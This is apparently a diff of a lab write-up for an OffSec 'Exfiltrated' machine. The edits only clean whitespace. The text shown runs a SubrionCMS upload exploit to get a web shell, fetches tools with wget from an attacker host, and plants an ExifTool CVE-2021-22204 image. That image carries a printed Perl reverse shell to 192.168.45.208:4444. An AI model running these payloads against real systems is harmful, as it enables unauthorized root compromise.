@@ -72,7 +72,7 @@ Ran the arbitrary file upload exploit to obtain a web shell:
 
 ```
 python3 49876.py -u http://exfiltrated.offsec/panel/ -l admin -p admin
-[+] SubrionCMS 4.2.1 - File Upload Bypass to RCE - CVE-2018-19422 
+[+] SubrionCMS 4.2.1 - File Upload Bypass to RCE - CVE-2018-19422
 
 [+] Trying to connect to: http://exfiltrated.offsec/panel/
 [+] Success!
@@ -84,7 +84,7 @@ python3 49876.py -u http://exfiltrated.offsec/panel/ -l admin -p admin
 [+] Generated webshell name: rxphdgplrjdjxkp
 
 [+] Trying to Upload Webshell..
-[+] Upload Success... Webshell path: http://exfiltrated.offsec/panel/uploads/rxphdgplrjdjxkp.phar 
+[+] Upload Success... Webshell path: http://exfiltrated.offsec/panel/uploads/rxphdgplrjdjxkp.phar
 
 $ whoami
 www-data
@@ -235,12 +235,12 @@ www-data@exfiltrated:/var/www/html/subrion/uploads$ cd /tmp
 www-data@exfiltrated:/tmp$ wget http://192.168.45.208:9001/linux/enum/pspy64
 
 www-data@exfiltrated:/tmp$ chmod +x pspy64
-www-data@exfiltrated:/tmp$ ./pspy64 
+www-data@exfiltrated:/tmp$ ./pspy64
 ...
-2026/11/19 13:37:01 CMD: UID=0     PID=80467  | /bin/sh -c bash /opt/image-exif.sh 
+2026/11/19 13:37:01 CMD: UID=0     PID=80467  | /bin/sh -c bash /opt/image-exif.sh
 ```
 
-Found that `/bin/sh -c bash /opt/image-exif.sh` is executed by `root` every minute.
+Found that `/bin/sh -c bash /opt/image-exif.sh` was executed by `root` every minute.
 
 Checked the permissions of `/opt/image-exif.sh` — it is owned by root and not writable by `www-data`:
 
@@ -254,7 +254,7 @@ Read the script contents:
 ```
 www-data@exfiltrated:/tmp$ cat /opt/image-exif.sh
 #! /bin/bash
-#07/06/18 A BASH script to collect EXIF metadata 
+#07/06/18 A BASH script to collect EXIF metadata
 
 echo -ne "\\n metadata directory cleaned! \\n\\n"
 
@@ -266,9 +266,9 @@ FILE=`openssl rand -hex 5`
 LOGFILE="$META/$FILE"
 
 echo -ne "\\n Processing EXIF metadata now... \\n\\n"
-ls $IMAGES | grep "jpg" | while read filename; 
-do 
-    exiftool "$IMAGES/$filename" >> $LOGFILE 
+ls $IMAGES | grep "jpg" | while read filename;
+do
+    exiftool "$IMAGES/$filename" >> $LOGFILE
 done
 
 echo -ne "\\n\\n Processing is finished! \\n\\n\\n"
@@ -286,7 +286,7 @@ www-data@exfiltrated:/tmp$ exiftool -ver
 Searched for vulnerabilities in ExifTool 11.88:
 
 ```
-searchsploit exiftool      
+searchsploit exiftool
 ----------------------------------------------------------------------------------- ---------------------------------
  Exploit Title                                                                     |  Path
 ----------------------------------------------------------------------------------- ---------------------------------
@@ -307,7 +307,7 @@ The exploit requires the `bzz` package (`sudo apt install bzz`).
 Generated a malicious image with the exploit, targeting the host on port 4444:
 
 ```
-python3 50911_modified.py -s 192.168.45.208 4444                                     
+python3 50911_modified.py -s 192.168.45.208 4444
 /home/kali/OSCP/50911_modified.py:61: SyntaxWarning: "\c" is an invalid escape sequence. Such sequences will not work in the future. Did you mean "\\c"? A raw string is also an option.
   payload = "(metadata \"\c${"
 
@@ -315,7 +315,7 @@ python3 50911_modified.py -s 192.168.45.208 4444
     ,~~`( )_( )-\|       / / / / |/ /  _/ ___/ __ \/ _ \/ _ \
         |/|  `--.       / /_/ /    // // /__/ /_/ / , _/ // /
 _V__v___!_!__!_____V____\____/_/|_/___/\___/\____/_/|_/____/....
-    
+
 RUNNING: UNICORD Exploit for CVE-2021-22204
 PAYLOAD: (metadata "\c${use Socket;socket(S,PF_INET,SOCK_STREAM,getprotobyname('tcp'));if(connect(S,sockaddr_in(4444,inet_aton('192.168.45.208')))){open(STDIN,'>&S');open(STDOUT,'>&S');open(STDERR,'>&S');exec('/bin/sh -i');};};")
 RUNTIME: DONE - Exploit image written to 'image.jpg'
@@ -331,7 +331,7 @@ www-data@exfiltrated:/var/www/html/subrion/uploads$ wget http://192.168.45.208:9
 Waited for the root cron job to process the image and caught a reverse shell as `root`:
 
 ```
-nc -nvlp 4444                                  
+nc -nvlp 4444
 listening on [any] 4444 ...
 connect to [192.168.45.208] from (UNKNOWN) [192.168.224.163] 33124
 /bin/sh: 0: can't access tty; job control turned off
